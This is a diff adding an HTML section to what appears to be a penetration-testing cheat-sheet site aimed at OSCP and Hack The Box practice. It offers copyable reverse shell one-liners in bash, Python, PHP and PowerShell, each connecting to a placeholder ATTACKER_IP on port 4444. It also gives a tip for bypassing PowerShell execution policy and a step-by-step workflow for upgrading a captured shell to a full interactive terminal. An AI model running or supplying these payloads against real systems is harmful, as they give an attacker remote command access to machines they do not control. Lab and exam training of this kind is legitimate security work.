@@ -1,0 +1,42 @@
+<section class="tool-section" id="shells" data-category="Post-Exploitation">
+  <div class="section-header">
+    <div class="section-icon">💻</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Post-Exploitation</div>
+      <h1 class="section-title">Shell Upgrades & One-Liners</h1>
+      <div class="section-desc">Essential reverse shell one-liners and PTY upgrade techniques. Tested and working across major platforms.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span></div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Reverse Shell One-Liners</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" data-desc="Bash reverse shell">
+        <div class="cmd-card-header"><span class="cmd-label">Bash Reverse Shell</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/4444 0&gt;&amp;1</div><div class="cmd-desc">Classic bash reverse shell. Requires bash (not sh). Most reliable on Linux — works even without nc installed.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"ATTACKER_IP\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\"/bin/bash\")'" data-desc="Python3 reverse shell with PTY">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Python3 Reverse Shell (PTY)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'python3 -c \'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"ATTACKER_IP\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\"/bin/bash\")\'')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKER_IP",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")'</div><div class="cmd-desc">Python reverse shell with built-in PTY spawn. More reliable than plain bash shell — gets a partial TTY immediately.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="php -r '$sock=fsockopen(\"ATTACKER_IP\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'" data-desc="PHP reverse shell">
+        <div class="cmd-card-header"><span class="cmd-label">PHP Reverse Shell</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'php -r \'$sock=fsockopen(\"ATTACKER_IP\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");\'')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">php -r '$sock=fsockopen("ATTACKER_IP",4444);exec("/bin/sh -i <&3 >&3 2>&3");'</div><div class="cmd-desc">PHP one-liner. Ideal when you have PHP code execution (RCE, webshell). Alternatively use PentestMonkey's PHP reverse shell script.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"" data-desc="PowerShell reverse shell">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ PowerShell Reverse Shell</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient(\'ATTACKER_IP\',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + \'PS \' + (pwd).Path + \'> \';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"</div><div class="cmd-desc">Full PowerShell reverse shell. <code>-nop</code> = no profile, <code>-c</code> = command. Bypass ExecutionPolicy if needed: <code>-ep bypass</code>.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">PTY Upgrade (Fully Interactive Shell)</div>
+    <div class="table-wrap" style="padding:16px">
+      <div class="workflow">
+        <div class="wf-step"><div class="wf-num">1</div><div class="wf-content"><div class="wf-title">Spawn PTY with Python</div><code class="wf-code">python3 -c 'import pty;pty.spawn("/bin/bash")'</code><div class="wf-desc">Also try: <code>script -qc /bin/bash /dev/null</code> or <code>perl -e 'exec "/bin/bash";'</code></div></div></div>
+        <div class="wf-step"><div class="wf-num">2</div><div class="wf-content"><div class="wf-title">Background the shell</div><code class="wf-code">Ctrl+Z</code></div></div>
+        <div class="wf-step"><div class="wf-num">3</div><div class="wf-content"><div class="wf-title">Fix terminal settings</div><code class="wf-code">stty raw -echo; fg</code><div class="wf-desc">This sends raw keystrokes and brings the shell back to foreground.</div></div></div>
+        <div class="wf-step"><div class="wf-num">4</div><div class="wf-content"><div class="wf-title">Set terminal type</div><code class="wf-code">export TERM=xterm-256color; export SHELL=bash</code><div class="wf-desc">Now you have: Ctrl+C (won't kill shell), tab completion, arrow keys, and full screen programs like vim/nano.</div></div></div>
+        <div class="wf-step"><div class="wf-num">5</div><div class="wf-content"><div class="wf-title">Fix terminal dimensions (optional)</div><code class="wf-code">stty rows 50 cols 200</code><div class="wf-desc">Get your local terminal size: <code>stty size</code> in new terminal tab, then set the same on target.</div></div></div>
+      </div>
+    </div>
+  </div>
+</section>
